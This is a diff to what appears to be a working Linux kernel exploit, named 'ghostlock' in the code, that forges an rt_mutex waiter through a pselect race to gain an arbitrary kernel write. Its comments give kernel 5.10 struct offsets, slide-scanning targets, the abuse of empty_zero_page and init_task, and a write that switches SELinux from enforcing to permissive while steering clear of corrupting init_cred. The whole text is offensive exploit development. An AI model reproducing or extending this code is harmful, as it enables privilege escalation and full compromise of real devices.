@@ -139,6 +139,7 @@ namespace ghostlock::route::select_stack {
 #include <sys/timerfd.h>
 
 #include "kernel/target.h"
+#include "profile/accessors.hpp"
 #include "session/exploit_session.hpp"
 
 /* The two Multicast stamp buffers intentionally remain dynamic stack frames.
@@ -154,6 +155,27 @@ namespace ghostlock::route::select_stack {
 using namespace ghostlock;
 
 namespace ghostlock::route {
+    /* Optional distinct targets for the two erased nodes (slide scanning). */
+    uintptr_t g_slide_tree_target = 0;
+    uintptr_t g_slide_pi_target = 0;
+
+    namespace {
+        /* GL_SEL_LOCKZERO slot budget: each armed walk dirties one 0x40 slot
+         * of empty_zero_page (spinlock+tree+owner). Past ~48 slots the zero
+         * page is too polluted for reliable userspace exec, and wrapping the
+         * 64-slot rotation reuses dirty slots whose wait_lock reads locked -
+         * the walk then retry-spins and wedges the boot (measured: W2-fail
+         * runs burned ~128 slot-uses over 64 slots). Exhausting the budget
+         * fails the route cleanly; the stage retry relaunches instead. */
+        std::atomic<int> g_lockzero_slots{0};
+        constexpr int kLockzeroBudget = 44;
+    }
+
+    bool lockzero_exhausted() noexcept {
+        return getenv("GL_SEL_LOCKZERO") &&
+               g_lockzero_slots.load(std::memory_order_relaxed) >= kLockzeroBudget;
+    }
+
     static double fops_elapsed_ms(struct timespec *ref) {
         return runtime_time::runtime_elapsed_ms(ref);
     }
@@ -315,15 +337,66 @@ namespace ghostlock::route {
                                       kernel::FAKE_WAITER_PRIO_OFF_SPLIT;
             const uint64_t prio_word =
                     select_stack::compact_prio_word(split_waiter, kernel::FAKE_WAITER_PRIO);
+            /* 5.10's flat waiter swaps the 6.1 field order (lock@0x30, task@0x38,
+             * prio@0x40), so word8 carries the fake lock the chain walk dequeues
+             * through and word9 must be a REAL task_struct for the post-erase
+             * wake_up_process(top_waiter->task) — init_task (swapper) is already
+             * running, making the wake a no-op instead of a fake-pointer walk. */
+            const uintptr_t task_field = split_waiter
+                                             ? session::g_exploit_session.heap.current.fake_task
+                                             : ghostlock::profile::slide_init_task();
             struct pselect_waiter_word words[] = {
+                /* UPSTREAM layout, execution-verified against the exact
+                 * v5.10.136 lib/rbtree.c in /tmp/rbtest: pc=VALUE, right=0,
+                 * left=TARGET makes rb_erase_cached store *(TARGET)=VALUE
+                 * (byte0 of the page+0x100 value is 0x00 -> enforcing
+                 * permissive) plus a harmless *(VALUE+8)=TARGET in-page.
+                 * The pc=TARGET-8 variant adds a *(VALUE)=TARGET-8 store that
+                 * corrupts init_cred on W2 - rejected. */
                 {2, (session::g_exploit_session.heap.current.fake_right), "tree_pc"},
                 {3, 0, "tree_right"},
-                {4, request->target, "tree_left"},
+                {4, (g_slide_tree_target ? g_slide_tree_target : request->target), "tree_left"},
                 {5, (session::g_exploit_session.heap.current.fake_right), "pi_pc"},
                 {6, 0, "pi_right"},
-                {7, request->target, "pi_left"},
-                {8, (session::g_exploit_session.heap.current.fake_task), "task"},
-                {9, (session::g_exploit_session.heap.current.fake_lock), "lock"},
+                {7, (g_slide_pi_target ? g_slide_pi_target : request->target), "pi_left"},
+                /* 5.10 struct rt_mutex_waiter (source-verified): task@+0x30,
+                 * lock@+0x38, prio@+0x40 (matches the deposit's 0x8c there).
+                 * The chain walk's line 584 takes raw_spin_trylock(
+                 * &waiter->lock): +0x38 MUST hold the zeroed fake-lock page,
+                 * or the walk retry-spins on a garbage spinlock (VM-measured
+                 * with init_task in the slot) and exits without erasing. The
+                 * +0x30 task slot is not read on this path. */
+                {8, task_field, "task"},
+                /* GL_SEL_LOCKZERO: point waiter->lock at empty_zero_page's
+                 * image alias instead of the spray page. The page-reclaim
+                 * handshake can misalign (VM-measured: stamps absent from
+                 * the leaked page; its base holds the mm template, so
+                 * trylock spins on a nonzero "spinlock"). empty_zero_page
+                 * is all-zero by definition: trylock succeeds, the waiters
+                 * tree reads empty, owner reads NULL - the walk proceeds
+                 * to the erase; its in-lock enqueue writes land in the
+                 * zero page (harmless numbers). */
+                /* GL_SEL_LOCKZERO: waiter->lock points into empty_zero_page,
+                 * advancing 0x40 bytes per route invocation. Each walk leaves
+                 * the lock acquired and its dead stack node enqueued in the
+                 * tree (spinlock=VALUE at +0, tree at +8), so reusing the
+                 * slot makes the next walk spin on a locked spinlock and
+                 * traverse a dead node (VM: spin; device: watchdog reboot
+                 * during W2). Fresh slot per route: 0x1000/0x40 = 64 slots,
+                 * enough for W1+W2+W3 attempts of one run. */
+                {9, (getenv("GL_SEL_LOCKZERO")
+                         ? []() -> uintptr_t {
+                               static uint32_t slot = 0;
+                               g_lockzero_slots.fetch_add(1, std::memory_order_relaxed);
+                               const uintptr_t off = 0x40 * (slot++ & 0x3f);
+                               const uintptr_t zbase = getenv("GL_KERNEL_VBASE")
+                                   ? strtoull(getenv("GL_KERNEL_VBASE"), nullptr, 16) +
+                                         (ghostlock::profile::empty_zero_page() -
+                                          ghostlock::kernel::KIMAGE_TEXT_BASE)
+                                   : ghostlock::profile::empty_zero_page();
+                               return zbase + off;
+                           }()
+                         : (session::g_exploit_session.heap.current.fake_lock)), "lock"},
                 {10, prio_word, "wake_prio"},
                 {11, 0, "deadline"},
                 {12, 0, "ww_ctx"},
@@ -432,6 +505,11 @@ namespace ghostlock::route::select_stack {
         int32_t successes_total = 0;
 
         for (int32_t attempt = 1; attempt <= attempts; attempt++) {
+            if (route::lockzero_exhausted()) {
+                pr_warning("pselect lockzero slot budget exhausted\n");
+                (void) fail(36, 0);
+                break;
+            }
             if (attempt > 1) {
                 const uintptr_t rebuilt = support::prepare_good_kernel_page(*request);
                 if (!rebuilt || !(session::g_exploit_session.heap.current.fake_lock) ||
@@ -453,6 +531,14 @@ namespace ghostlock::route::select_stack {
             race->consumer_stop.store(0);
             uint32_t delay_usec = route::route_delay_usec(this, attempt);
             race->route_delay_usec.store(delay_usec);
+            /* Arm BEFORE the syscall (upstream semantics): the consumer's
+             * enter delay (select_enter_delay_us) holds the walk until the
+             * pselect has copied the deposit and parked in-kernel; the walk
+             * then reads the node while the deposit is live. Arming after
+             * the syscall lets the intervening log/restore syscalls on this
+             * thread clobber the deepest deposit words (VM-measured §94:
+             * word9 survived at +0x38 while pc/left at +0x00 were
+             * overwritten by kernel pointers). */
             race->consumer_go.store(attempt);
 
             pr_info("pselect pre-select attempt=%d/%d compact=%d +%.0fms\n",
